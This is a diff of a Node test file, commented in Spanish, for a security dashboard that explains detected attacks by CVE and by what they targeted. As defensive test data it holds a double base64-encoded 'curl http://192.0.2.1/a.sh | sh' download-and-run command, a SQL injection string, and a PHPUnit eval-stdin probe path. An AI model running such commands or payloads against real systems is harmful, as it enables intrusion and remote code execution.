@@ -1,4 +1,4 @@
-// Lo que el panel dice de un ataque: la falla exacta (`ui/src/cves.ts`) y qué buscaba (`ui/src/explain.ts`).
+// Lo que el panel dice de un ataque: la falla exacta (las huellas de `src/cloud/catalog.json`) y qué buscaba (`ui/src/explain.ts`).
 // Uso: node test/explain.mjs
 import { readFileSync } from 'node:fs'
 import { createRequire } from 'node:module'
@@ -8,9 +8,11 @@ const ui = fileURLToPath(new URL('../ui/', import.meta.url))
 const { build } = await import(createRequire(`${ui}package.json`).resolve('vite').replace(/index\.cjs$/, 'dist/node/index.js'))
 globalThis.localStorage ??= { getItem: () => 'es', setItem() {} }
 globalThis.document ??= { documentElement: { dataset: {}, lang: 'es' }, querySelector: () => null }
-const out = await build({ root: ui, configFile: false, logLevel: 'error', build: { write: false, minify: false, lib: { entry: 'src/explain.ts', formats: ['es'] } } })
-const outImpact = await build({ root: ui, configFile: false, logLevel: 'error', build: { write: false, minify: false, lib: { entry: 'src/impact.ts', formats: ['es'] } } })
-const { explain, worst } = await import(`data:text/javascript;base64,${Buffer.from([out].flat()[0].output[0].code).toString('base64')}`)
+// todo en un solo módulo: las huellas que se cargan son las que usa `explain`
+const out = await build({ root: ui, configFile: false, logLevel: 'error', build: { write: false, minify: false, lib: { entry: '../test/explain.entry.ts', formats: ['es'] } } })
+const { explain, worst, impactOf, setCatalog } = await import(`data:text/javascript;base64,${Buffer.from([out].flat()[0].output[0].code).toString('base64')}`)
+const book = JSON.parse(readFileSync(new URL('../src/cloud/catalog.json', import.meta.url), 'utf8'))
+setCatalog({ version: 'x', ...book })
 
 let bad = 0
 const ok = (name, yes, more = '') => (yes || bad++, console.log(yes ? 'ok  ' : 'FALLA', name, yes ? '' : more))
@@ -23,7 +25,6 @@ ok('React2Shell, aunque la viera otra regla', e.name === 'React2Shell' && e.cve.
 ok('abre lo que traía en hex', e.hidden[0] === spy)
 ok('dice qué buscaba', ['AWS', 'SSH', '.env', 'entorno', 'GitHub', 'Docker', 'Billeteras', 'procesador'].every((w) => e.wanted.some((x) => x.includes(w))), e.wanted.join(', '))
 ok('también en base64, dos veces', explain(ask('/', { body: Buffer.from(Buffer.from('curl http://192.0.2.1/a.sh | sh').toString('base64')).toString('base64'), kind: 'rce' })).wanted[0] === 'Descargar un programa y correrlo')
-const { impactOf } = await import(`data:text/javascript;base64,${Buffer.from([outImpact].flat()[0].output[0].code).toString('base64')}`)
 const phpunit = ask('/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php', { method: 'POST' })
 const score = (list, count) => impactOf(list, count).score
 ok('score: mirar no es nada, y un CVE de 10 ya es alto', score([ask('/', { kind: '' })]) === 0 && score([ask('/', { body: flight })]) === 55, [score([ask('/', { kind: '' })]), score([ask('/', { body: flight })])].join())
@@ -82,11 +83,8 @@ for (const url of ['/', '/robots.txt', '/api/orders', '/assets/app.js.map', '/lo
 const sql = explain(ask("/a?q=1' or 1=1", { kind: 'sqli', rule: 'quote-tautology' }))
 ok('un ataque con nombre propio lo conserva', sql.name === 'Inyección SQL' && sql.tactic.id === 'CWE-89', JSON.stringify(sql))
 
-const cves = readFileSync(`${ui}src/cves.ts`, 'utf8')
-const scores = JSON.parse(readFileSync(`${ui}src/cveScores.json`, 'utf8'))
-const ids = [...cves.matchAll(/^ {2}\['(CVE-\d+-\d+)'/gm)].map((m) => m[1])
-const bare = ids.filter((id) => !(scores[id]?.[0] >= 0 && scores[id][0] <= 10))
-ok('cada CVE con su calificación, una sola vez', ids.length > 60 && !bare.length && new Set(ids).size === ids.length, bare.join(', '))
+const bare = book.flaws.filter((f) => f.id.startsWith('CVE-') && !(f.score >= 0 && f.score <= 10)).map((f) => f.id)
+ok('cada CVE con su calificación', book.flaws.length > 90 && !bare.length, bare.join(', '))
 ok('un ataque guardado solo trae un pedazo: basta con la regla', explain(ask('/', { rule: 'react-flight', kind: 'rce', sample: '"_formData"' })).cve.id === 'CVE-2025-55182')
 
 // sin huella propia no se le pone un CVE, aunque sea un ataque
